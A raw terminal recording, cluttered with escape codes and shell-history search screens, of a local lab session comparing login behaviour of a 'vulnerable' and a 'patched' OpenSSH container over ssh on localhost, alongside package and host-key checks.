+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hssh -F /dev/null \
+  -o HostKeyAlgorithms=ssh-ed25519 \[K
+  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \[K
+  -o PreferredAuthentications=password \[K
+  -o NumberOfPasswordPrompts=1 \[K
+  -o ConnectTimeout=15 \[K
+  -p 2223 donor@127.0.0.1 id[K[6A[26D[32ms[32ms[32mh[39m[4C[4m/[4md[4me[4mv[4m/[4mn[4mu[4ml[4ml[24m[6B[10C[?2004l
+donor@127.0.0.1's password: 
+donor@127.0.0.1: Permission denied (publickey,password,keyboard-interactive).
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;31m❯[0m [K[?2004hecho "SSH exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mS[33mS[33mH[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+SSH exit code: 255
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose logs \
+  --no-color --timestamps --tail=40 patched[K[A[41D[32md[32mo[32mc[32mk[32me[32mr[39m[1B[28C[4mp[4ma[4mt[4mc[4mh[4me[4md[24m[?2004l
+sshole-patched  | 2026-12-15T22:35:38.708900733Z Server listening on 0.0.0.0 port 22.
+sshole-patched  | 2026-12-15T22:35:38.714470702Z Server listening on :: port 22.
+sshole-patched  | 2026-12-15T22:58:42.853781549Z Connection from 172.18.0.1 port 56840 on 172.18.0.2 port 22 rdomain ""
+sshole-patched  | 2026-12-15T22:59:13.576011312Z Accepted password for donor from 172.18.0.1 port 56840 ssh2
+sshole-patched  | 2026-12-15T22:59:13.613865129Z User child is on pid 21
+sshole-patched  | 2026-12-15T22:59:13.683967792Z Starting session: command for donor from 172.18.0.1 port 56840 id 0
+sshole-patched  | 2026-12-15T22:59:13.724765594Z Received disconnect from 172.18.0.1 port 56840:11: disconnected by user
+sshole-patched  | 2026-12-15T22:59:13.726292586Z Disconnected from user donor 172.18.0.1 port 56840
+sshole-patched  | 2026-12-15T22:59:31.867081056Z Connection from 172.18.0.1 port 36362 on 172.18.0.2 port 22 rdomain ""
+sshole-patched  | 2026-12-15T22:59:35.866752755Z Failed password for donor from 172.18.0.1 port 36362 ssh2
+sshole-patched  | 2026-12-15T22:59:35.883224676Z Connection closed by authenticating user donor 172.18.0.1 port 36362 [preauth]
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose exec vulnerable sh[59D[32md[32mo[32mc[32mk[32me[32mr[39m[40C[4mv[4mu[4ml[4mn[4me[4mr[4ma[4mb[4ml[4me[24m[3C[?2004l
+/ # [6nuname -m
+x86_64
+/ # [6napk list --installed openssh openssh-server musl
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/main: No such file or directory
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/community: No such file or directory
+openssh-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+openssh-server-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+musl-1.2.2-r9 x86_64 {musl} (MIT) [installed]
+/ # [6nssh-keygen -lf /etc/ssh/ssh_host_ed25519_key.pub
+256 SHA256:PSy6h07cVidl8welGYcuRfsNDWcztHfjIOUBBs8It+A root@41bcb960380f (ED25519)
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hssh -F /dev/null \
+  -o HostKeyAlgorithms=ssh-ed25519 \[K
+  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \[K
+  -o PreferredAuthentications=password \[K
+  -o NumberOfPasswordPrompts=1 \[K
+  -o ConnectTimeout=15 \[K
+  -p 2222 donor@127.0.0.1 id[K[6A[26D[32ms[32ms[32mh[39m[4C[4m/[4md[4me[4mv[4m/[4mn[4mu[4ml[4ml[24m[6B[10C[?2004l
+The authenticity of host '[127.0.0.1]:2222 ([127.0.0.1]:2222)' can't be established.
+ED25519 key fingerprint is: SHA256:PSy6h07cVidl8welGYcuRfsNDWcztHfjIOUBBs8It+A
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '[127.0.0.1]:2222' (ED25519) to the list of known hosts.
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+donor@127.0.0.1's password: 
+uid=1000(donor) gid=1000(donor) groups=1000(donor)
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  02:01 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h
+[?1049h[?1000h[?1002h[?1003h[?1015h[?1006h[?2004h[>13u[1;2H[1mAtuin v18.23.0[1;37H[22m[38;5;8;49m                         [1m<esc>[22m: exit, [1m<tab>[22m: edit, [1m<enter>[22m: run, [1m<ctrl-o>[22m: inspect                                                           [2;3H[1m[38;5;15;49mSearch[2;10H[22m[39;49m│[2;12HInspect[25;2H[[25;8HGLOBAL[25;19H][39m[49m[59m[0m[?25h[25;21H[3;5H[38;5;2;49m501ms[3;11H[38;5;4;49m  32m ago[3;21H[38;5;10;49mlimactl[3;29H[39;49mshell[3;35Hsshole-x86[3;46Huname[3;52H[38;5;6;49m-m[4;5H[38;5;2;49m   2s[4;11H[38;5;4;49m  32m ago[4;21H[38;5;10;49mlimactl[4;29H[39;49mshell[4;35Hsshole-x86[4;46Hdocker[4;53Hinfo[4;58H\^J[4;62H[38;5;6;49m--format[4;71H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[5;5H[38;5;2;49m   1s[5;11H[38;5;4;49m  29m ago[5;21H[38;5;10;49mlimactl[5;29H[39;49mdelete[5;36H\^J[5;40Hlabenv-arm64[5;53H\^J[5;57Hlabenv-arm64-clean[5;76H\^J[5;80Hlabenv-arm64-old[5;97H\^J[5;101Hlabenv-x86[6;5H[38;5;2;49m130ms[6;11H[38;5;4;49m  27m ago[6;21H[38;5;10;49mgit[6;25H[39;49mswitch[6;32H[38;5;6;49m-c[6;35H[39;49msecurity-analysis[7;5H[38;5;2;49m147ms[7;11H[38;5;4;49m  27m ago[7;21H[38;5;10;49mdocker[7;28H[39;49mcontext[7;36Hcreate[7;43Hlima-sshole-x86[7;59H[38;5;6;49m--docker[7;68H[38;5;3;49m"host=unix:///Users/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[8;5H[38;5;2;49m565ms[8;11H[38;5;4;49m  27m ago[8;21H[38;5;10;49mdocker[8;28H[38;5;6;49m--context[8;38H[39;49mlima-sshole-x86[8;54Hinfo[8;59H\^J[8;63H[38;5;6;49m--format[8;72H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[9;5H[38;5;2;49m  46s[9;11H[38;5;4;49m  26m ago[9;21H[38;5;10;49mdocker[9;28H[38;5;6;49m--context[9;38H[39;49mlima-sshole-x86[9;54Hcompose[9;62Hup[9;65H[38;5;6;49m-d[9;68H--build[10;5H[38;5;2;49m443ms[10;11H[38;5;4;49m  25m ago[10;21H[38;5;10;49m^Jdocker[10;30H[38;5;6;49m--context[10;40H[39;49mlima-sshole-x86[10;56Hcompose[10;64Hps[10;67H[38;5;6;49m-a[11;3H[39;49m9[11;5H[38;5;2;49m 79ms[11;11H[38;5;4;49m  12m ago[11;21H[38;5;10;49mmkdir[11;27H[38;5;6;49m-p[11;30H[39;49mevidence/security-analysis[12;3H8[12;5H[38;5;2;49m   0s[12;11H[38;5;4;49m  11m ago[12;21H[38;5;10;49mscript[12;28H[38;5;6;49m-q[12;31H[38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[13;3H[39;49m7[13;5H[38;5;2;49m 43ms[13;11H[38;5;4;49m  11m ago[13;21H[38;5;10;49mdate[13;26H[38;5;6;49m-u[14;3H[39;49m6[14;5H[38;5;2;49m330ms[14;11H[38;5;4;49m  11m ago[14;21H[38;5;10;49mdocker[14;28H[38;5;6;49m--context[14;38H[39;49mlima-sshole-x86[14;54Hcompose[14;62Hps[14;65H[38;5;6;49m-a[15;3H[39;49m5[15;5H[38;5;2;49m   5m[15;11H[38;5;4;49m   9m ago[15;21H[38;5;10;49mdocker[15;28H[38;5;6;49m--context[15;38H[39;49mlima-sshole-x86[15;54Hcompose[15;62Hexec[15;67Hpatched[15;75Hsh[16;3H4[16;5H[38;5;1;49m   4s[16;11H[38;5;4;49m   2m ago[16;21H[38;5;10;49mssh[16;25H[38;5;6;49m-F[16;28H[39;49m/dev/null[16;38H\^J[16;42H[38;5;6;49m-o[16;45H[39;49mHostKeyAlgorithms=ssh-ed25519[16;75H\^J[16;79H[38;5;6;49m-o[16;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[16;123H\^J[16;127H[38;5;6;49m-o[16;130H[39;49mConnectTimeout=15[16;148H\^J[16;152H[38;5;6;49m-p[16;155H[39;49m2223[16;160Hdonor@127.0.0.1[16;176Hid[17;3H3[17;5H[38;5;2;49m 37ms[17;11H[38;5;4;49m   1m ago[17;21H[38;5;10;49mecho[17;26H[38;5;3;49m"SSH exit code: [38;5;13;49m$?[38;5;3;49m"[18;3H[39;49m2[18;5H[38;5;2;49m332ms[18;11H[38;5;4;49m   1m ago[18;21H[38;5;10;49mdocker[18;28H[38;5;6;49m--context[18;38H[39;49mlima-sshole-x86[18;54Hcompose[18;62Hlogs[18;67H\^J[18;71H[38;5;6;49m--no-color[18;82H--timestamps[18;95H--tail=40[18;105H[39;49mpatched[19;3H1[19;5H[38;5;2;49m  20s[19;11H[38;5;4;49m  50s ago[19;21H[38;5;10;49mdocker[19;28H[38;5;6;49m--context[19;38H[39;49mlima-sshole-x86[19;54Hcompose[19;62Hexec[19;67Hvulnerable[19;78Hsh[20;3H>[20;5H[38;5;2;49m  22s[20;11H[38;5;4;49m  25s ago[20;21H[1m[38;5;1;49mssh -F /dev/null \^J -o HostKeyAlgorithms=ssh-ed25519 \^J -o UserKnownHostsFil…berOfPasswordPrompts=1 \^J -o ConnectTimeout=15 \^J -p 2222 donor@127.0.0.1 id[21;2H[22m[39;49m[[21;8HGLOBAL[21;19H][22;2H[38;5;8;49mssh -F /dev/null \                                                                                                                                                              [23;2H  -o HostKeyAlgorithms=ssh-ed25519 \                                                                                                                                            [24;2H  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \                                                                                                                [25;2H  -o PreferredAuthentications=password \                                                                                                                                        [39m[49m[59m[0m[?25h[21;21H[1;159H[38;5;8;49mhistory[1;167Hcount:[1;174H2153[39m[49m[59m[0m[?25h[21;21H[1;2H[1m[38;5;1;49mAtuin v18.23.0 - UPDATE[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[20;14H[38;5;4;49m6[39m[49m[59m[0m[?25h[21;21H[19;14H[38;5;4;49m1[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[20;14H[38;5;4;49m7[39m[49m[59m[0m[?25h[21;21H[19;14H[38;5;4;49m2[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[17;14H[38;5;4;49m2[19;14H3[20;14H8[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[3;5H[38;5;2;49m   3m[3;13H[38;5;4;49m53[3;21H[38;5;10;49mbrew[39;49m instal[3;33H lima q[3;41Hmu lima-additional-guestagents[4;8H[38;5;2;49m8m[4;13H[38;5;4;49m47[4;30H[39;49mtart[4;35H\^J [38;5;6;49m--name=sshole-x86[39;49m \^J [38;5;6;49m-[4;63Hvm-type=qemu[39;49m \^J [38;5;6;49m--arch=x86_64[39;49m \^J [38;5;6;49m--cpus=2[39;49m \^J [38;5;6;49m--memory=4[4;122H[39;49m\^J[4;126H[38;5;6;49m--disk=30[4;136H[39;49m\^J[4;140Htemplate:docker[5;5H[38;5;2;49m123m[5;13H[38;5;4;49m32[5;29H[39;49mlist^J[5;36H   [5;40H            [5;53H   [5;57H                  [5;76H   [5;80H                [5;97H   [5;101H          [6;5H[38;5;2;49m501[6;13H[38;5;4;49m32[6;21H[38;5;10;49ml[6;23Hmactl[39;49m s[6;31Hell[6;36Hshole-x86 uname [38;5;6;49m-m[7;5H[38;5;2;49m   2[7;13H[38;5;4;49m32[7;21H[38;5;10;49mlimactl[39;49m shell sshole-x86 docker info \^J [38;5;6;49m--fo[7;67Hmat[39;49m [38;5;3;49m'OS={{.OSType}} A[7;89Hchitecture={{.Architecture}}'[39;49m                 [8;5H[38;5;2;49m   1[8;14H[38;5;4;49m9[8;21H[38;5;10;49mlimactl[39;49m delete \^J l[8;42Hbenv-arm64 \^J labenv-arm64-clean \^J labenv-arm64-old \^J labenv-x86        [9;5H[38;5;2;49m130m[9;14H[38;5;4;49m7[9;21H[38;5;10;49mgit[39;49m switch [38;5;6;49m-c[39;49m security-ana[9;48Hysis [9;54H       [9;62H  [9;65H  [9;68H       [10;5H[38;5;2;49m1[10;7H7[10;14H[38;5;4;49m7[10;21H[38;5;10;49mdocker[39;49m context create lima-sshole-x86 [38;5;6;49m--docker[39;49m [38;5;3;49m"host=unix:///Users/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[11;3H[39;49m [11;5H[38;5;2;49m565[11;13H[38;5;4;49m27[11;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 [11;55Hnfo[11;59H\^J[11;63H[38;5;6;49m--format[11;72H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[12;3H[39;49m [12;7H[38;5;2;49m46[12;13H[38;5;4;49m26[12;21H[38;5;10;49mdocker[12;29H[38;5;6;49m-context[39;49m lima-sshole-x86 compose up [38;5;6;49m-d[39;49m [38;5;6;49m--build[39;49m                          [13;3H9[13;5H[38;5;2;49m4[13;13H[38;5;4;49m25[13;21H[38;5;10;49m^Jdocker[13;30H[38;5;6;49m--context[13;40H[39;49mlima-sshole-x86[13;56Hcompose[13;64Hps[13;67H[38;5;6;49m-a[14;3H[39;49m8[14;5H[38;5;2;49m 79[14;14H[38;5;4;49m2[14;21H[38;5;10;49mmkdir[39;49m [38;5;6;49m-p[39;49m evidence/security-analysis     [14;62H  [14;65H  [15;3H7[15;8H[38;5;2;49m0s[15;13H[38;5;4;49m11[15;21H[38;5;10;49mscript[15;29H[38;5;6;49mq[39;49m [38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[16;3H[39;49m6[16;5H[38;5;2;49m 43ms[16;13H[38;5;4;49m11[16;21H[38;5;10;49mdate[39;49m [38;5;6;49m-u[39;49m         [16;38H   [16;42H  [16;45H                             [16;75H   [16;79H  [16;82H                                        [16;123H   [16;127H  [16;130H                 [16;148H   [16;152H  [16;155H    [16;160H               [16;176H  [17;3H5[17;5H[38;5;2;49m3[17;7H0[17;13H[38;5;4;49m11[17;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86[17;54Hcompose[17;62Hps[17;65H[38;5;6;49m-a[18;3H[39;49m4[18;5H[38;5;2;49m   5m[18;14H[38;5;4;49m9[18;62H[39;49mexec[18;67Hpatched sh    [18;82H            [18;95H         [18;105H       [19;3H3[19;5H[38;5;1;49m   4s[19;13H[38;5;4;49m 2m[19;21H[38;5;10;49mssh[39;49m [38;5;6;49m-F[19;28H[39;49m/dev/null[19;38H\^J [38;5;6;49m-o[39;49m H[19;47HstKeyAlg[19;56Hrithms=ssh-ed25519 \^J [38;5;6;49m-o[19;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[19;123H\^J[19;127H[38;5;6;49m-o[19;130H[39;49mConnectTimeout=15[19;148H\^J[19;152H[38;5;6;49m-p[19;155H[39;49m2223[19;160Hdonor@127.0.0.1[19;176Hid[20;3H2[20;6H[38;5;2;49m37m[20;13H[38;5;4;49m 2m[20;21H[38;5;10;49mecho[39;49m [38;5;3;49m"SSH exit code: [38;5;13;49m$?[38;5;3;49m"[39;49m                                                                                                                                     [21;2H 1[21;5H[38;5;2;49m332ms[39;49m [38;5;4;49m   1m ago[21;21H[38;5;10;49mdocker[21;28H[38;5;6;49m--context[21;38H[39;49mlima-sshole-x86[21;54Hcompose[21;62Hlogs[21;67H\^J[21;71H[38;5;6;49m--no-color[21;82H--timestamps[21;95H--tail=40[21;105H[39;49mpatched[22;2H > [38;5;2;49m  20s[39;49m [38;5;4;49m  53s ago[39;49m [1m[38;5;1;49mdocker --context lima-sshole-x86 compose exec vulnerable sh[22m[39;49m                                                                                                  [23;2H   [38;5;2;49m  22s[39;49m [38;5;4;49m  28s ago[39;49m [38;5;10;49mssh[39;49m [38;5;6;49m-F[39;49m /dev/null \^J [38;5;6;49m-o[39;49m HostKeyAlgorithms=ssh-ed25519 \^J [38;5;6;49m-o[39;49m UserKnownHostsFil…berOfPasswordPrompts=1 \^J [38;5;6;49m-o[39;49m ConnectTimeout=15 \^J [38;5;6;49m-p[39;49m 2222 donor@127.0.0.1 id[24;2H[     GLOBAL     ]                                                                                                                                                              [25;2H[38;5;8;49mdocker --context lima-sshole-x86 compose[25;43Hexec[25;48Hvulnerable[25;59Hsh[39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[22;14H[38;5;4;49m4[23;14H9[39m[49m[59m[0m[?25h[24;21H[3;8H[38;5;2;49m8[3;13H[38;5;4;49m47[3;21H[38;5;10;49mlimactl[39;49m start \^J[3;39H[38;5;6;49m--name=sshole-x86[39;49m \^J [38;5;6;49m--vm-type=qemu[3;76H[39;49m\^J[3;80H[38;5;6;49m--arch=x86_64[3;94H[39;49m\^J[3;98H[38;5;6;49m--cpus=2[3;107H[39;49m\^J[3;111H[38;5;6;49m--memory=4[3;122H[39;49m\^J[3;126H[38;5;6;49m--disk=30[3;136H[39;49m\^J[3;140Htemplate:docker[4;5H[38;5;2;49m123ms[4;13H[38;5;4;49m32[4;29H[39;49mlist^J   [4;39H                 [4;57H   [4;61H              [4;76H   [4;80H             [4;94H   [4;98H        [4;107H   [4;111H          [4;122H   [4;126H         [4;136H   [4;140H               [5;5H[38;5;2;49m501[5;29H[39;49mshell sshole-x86[5;46Huname[5;52H[38;5;6;49m-m[6;5H[38;5;2;49m   2[6;46H[39;49mdock[6;51Hr info[6;58H\^J[6;62H[38;5;6;49m--format[6;71H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[7;8H[38;5;2;49m1[7;13H[38;5;4;49m29[7;29H[39;49mdelete \^J labenv-arm64[7;53H\^J labenv-arm64-clean \^J labenv-arm64-old \^J labenv-x86       [8;5H[38;5;2;49m130m[8;14H[38;5;4;49m7[8;21H[38;5;10;49mg[8;23Ht[39;49m switch [38;5;6;49m-c[39;49m security-analysis[8;53H   [8;57H                  [8;76H   [8;80H                [8;97H   [8;101H          [9;6H[38;5;2;49m47[9;21H[38;5;10;49mdocker[39;49m context create lim[9;47H-s[9;50Hhole-x86[9;59H[38;5;6;49m--docker[9;68H[38;5;3;49m"host=unix:///Users/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[10;5H[38;5;2;49m565[10;28H[38;5;6;49m--context[39;49m lima-sshole-x86 info[10;59H\^J [38;5;6;49m--format[39;49m [38;5;3;49m'OS={{.OSTyp[10;85H}} Architecture={{.Architecture}}'[39;49m                [11;3H9[11;5H[38;5;2;49m  46[11;14H[38;5;4;49m6[11;54H[39;49mcompose up [38;5;6;49m-d[39;49m [38;5;6;49m--build[39;49m                                            [12;3H8[12;5H[38;5;2;49m443m[12;14H[38;5;4;49m5[12;21H[38;5;10;49m^Jdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose ps [38;5;6;49m-a[39;49m      [13;3H7[13;5H[38;5;2;49m 79[13;13H[38;5;4;49m12[13;21H[38;5;10;49mmk[13;24Hir[39;49m [38;5;6;49m-p[13;30H[39;49mevidence/security-analysis       [13;64H  [13;67H  [14;3H6[14;6H[38;5;2;49m  0[14;14H[38;5;4;49m1[14;21H[38;5;10;49mscr[14;25Hpt[39;49m [38;5;6;49m-q[39;49m [38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[15;3H[39;49m5[15;6H[38;5;2;49m43m[15;21H[38;5;10;49mdate[39;49m [38;5;6;49m-u[39;49m  [15;31H                                                                      [16;3H4[16;5H[38;5;2;49m330[16;22H[38;5;10;49mocker[39;49m [38;5;6;49m--context[16;38H[39;49mlima-sshole-x86[16;54Hcompose[16;62Hps[16;65H[38;5;6;49m-a[17;3H[39;49m3[17;5H[38;5;2;49m   5m[17;13H[38;5;4;49m 9[17;62H[39;49mexec patched[17;75Hsh[18;3H2[18;5H[38;5;1;49m   4s[18;14H[38;5;4;49m2[18;21H[38;5;10;49mssh[39;49m [38;5;6;49m-F[18;28H[39;49m/dev/null[18;38H\^J [38;5;6;49m-o[39;49m H[18;47HstKeyAlg[18;56Hrithms=ssh-ed25519[18;75H\^J[18;79H[38;5;6;49m-o[18;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[18;123H\^J[18;127H[38;5;6;49m-o[18;130H[39;49mConnectTimeout=15[18;148H\^J[18;152H[38;5;6;49m-p[18;155H[39;49m2223[18;160Hdonor@127.0.0.1[18;176Hid[19;3H1[19;5H[38;5;2;49m 37ms[19;21H[38;5;10;49mec[19;24Ho[39;49m [38;5;3;49m"SSH exit code: [38;5;13;49m$?[38;5;3;49m"[39;49m                             [19;75H   [19;79H  [19;82H                                        [19;123H   [19;127H  [19;130H                 [19;148H   [19;152H  [19;155H    [19;160H               [19;176H  [20;3H>[20;5H[38;5;2;49m3[20;7H2[20;14H[38;5;4;49m1[20;21H[1m[38;5;1;49mdocker --context lima-sshole-x86 compose logs \^J --no-color --timestamps --tail=40 patched[21;3H[22m[39;49m [21;5H[38;5;2;49m  [21;8H0[21;13H[38;5;4;49m54s[21;62H[39;49mexec[21;67Hvulnerable sh [21;82H            [21;95H         [21;105H       [22;3H [22;8H[38;5;2;49m2[22;13H[38;5;4;49m29[22;21H[38;5;10;49mssh[39;49m [38;5;6;49m-F[39;49m /dev/null \^J [38;5;6;49m-o[39;49m HostKeyAlgorithms=ssh-ed25519 \^J [38;5;6;49m-o[22;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[22;123H\^J[22;127H[38;5;6;49m-o[22;130H[39;49mConnectTimeout=15[22;148H\^J[22;152H[38;5;6;49m-p[22;155H[39;49m2222[22;160Hdonor@127.0.0.1[22;176Hid[23;2H[[23;5H   GLOBAL     ][23;21H   [23;25H  [23;28H         [23;38H   [23;42H  [23;45H                             [23;75H   [23;79H  [23;82H                                        [23;123H   [23;127H  [23;130H                 [23;148H   [23;152H  [23;155H    [23;160H               [23;176H  [24;2H[38;5;8;49mdocker --context lima-sshole-x86 compose logs \                                                                                                                                 [25;2H  --no-col[25;13Hr --[25;18Himestamps --tail=40 [25;39Hatch[25;44Hd  [25;48H          [25;59H  [39m[49m[59m[0m[?25h[23;21H[4;14H[38;5;4;49m3[39m[49m[59m[0m[?25h[23;21H[3;8H[38;5;2;49m3[3;13H[38;5;4;49m53[3;21H[38;5;10;49mbrew[39;49m install lima[3;39Hqemu lima-additional-guestagents    [3;76H   [3;80H             [3;94H   [3;98H        [3;107H   [3;111H          [3;122H   [3;126H         [3;136H   [3;140H               [4;5H[38;5;2;49m   8m[4;13H[38;5;4;49m47[4;29H[39;49mstart \^J[4;39H[38;5;6;49m--name=sshole-x86[4;57H[39;49m\^J[4;61H[38;5;6;49m--vm-type=qemu[4;76H[39;49m\^J[4;80H[38;5;6;49m--arch=x86_64[4;94H[39;49m\^J[4;98H[38;5;6;49m--cpus=2[4;107H[39;49m\^J[4;111H[38;5;6;49m--memory=4[4;122H[39;49m\^J[4;126H[38;5;6;49m--disk=30[4;136H[39;49m\^J[4;140Htemplate:docker[5;5H[38;5;2;49m123[5;14H[38;5;4;49m3[5;29H[39;49mlist^J          [5;46H     [5;52H  [6;5H[38;5;2;49m501m[6;46H[39;49munam[6;51H [38;5;6;49m-m[39;49m   [6;58H   [6;62H        [6;71H                                               [7;8H[38;5;2;49m2[7;13H[38;5;4;49m32[7;29H[39;49mshell sshole-x86 docker[7;53Hinfo \^J [38;5;6;49m--format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[8;5H[38;5;2;49m   1[8;14H[38;5;4;49m9[8;21H[38;5;10;49ml[8;23Hmactl[39;49m delete \^J labenv-arm64[8;53H\^J[8;57Hlabenv-arm64-clean[8;76H\^J[8;80Hlabenv-arm64-old[8;97H\^J[8;101Hlabenv-x86[9;6H[38;5;2;49m30[9;21H[38;5;10;49mgit[39;49m switch [38;5;6;49m-c[39;49m security-an[9;47Hly[9;50His      [9;59H        [9;68H                                                                   [10;5H[38;5;2;49m147[10;28H[39;49mcontext create lima-sshole-x86[10;59H[38;5;6;49m--docker[39;49m [38;5;3;49m"host=unix:///Us[10;85Hrs/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[11;5H[38;5;2;49m565m[11;14H[38;5;4;49m7[11;54H[39;49minfo \^J [38;5;6;49m--format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[12;5H[38;5;2;49m  46[12;14H[38;5;4;49m6[12;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose up [38;5;6;49m-d[39;49m [38;5;6;49m--build[13;5H[38;5;2;49m443[13;13H[38;5;4;49m25[13;21H[38;5;10;49m^J[13;24Hocker[13;30H[38;5;6;49m--context[39;49m lima-sshole-x86 compose[13;64Hps[13;67H[38;5;6;49m-a[14;6H[38;5;2;49m79m[14;14H[38;5;4;49m2[14;21H[38;5;10;49mmkd[14;25Hr[39;49m [38;5;6;49m-p[39;49m evidence/security-analysis                                             [15;6H[38;5;2;49m  0[15;21H[38;5;10;49mscript[39;49m [38;5;6;49m-q[15;31H[38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[16;5H[38;5;2;49m 43[16;22H[38;5;10;49mate[39;49m [38;5;6;49m-u[39;49m         [16;38H               [16;54H       [16;62H  [16;65H  [17;5H[38;5;2;49m330ms[17;13H[38;5;4;49m11[17;62H[39;49mps [38;5;6;49m-a[39;49m       [17;75H  [18;5H[38;5;2;49m   5m[18;14H[38;5;4;49m9[18;21H[38;5;10;49mdocker[18;28H[38;5;6;49m--context[18;38H[39;49mlima-ssh[18;47Hle-x86 c[18;56Hmpose exec patched[18;75Hsh [18;79H  [18;82H                                        [18;123H   [18;127H  [18;130H                 [18;148H   [18;152H  [18;155H    [18;160H               [18;176H  [19;5H[38;5;1;49m   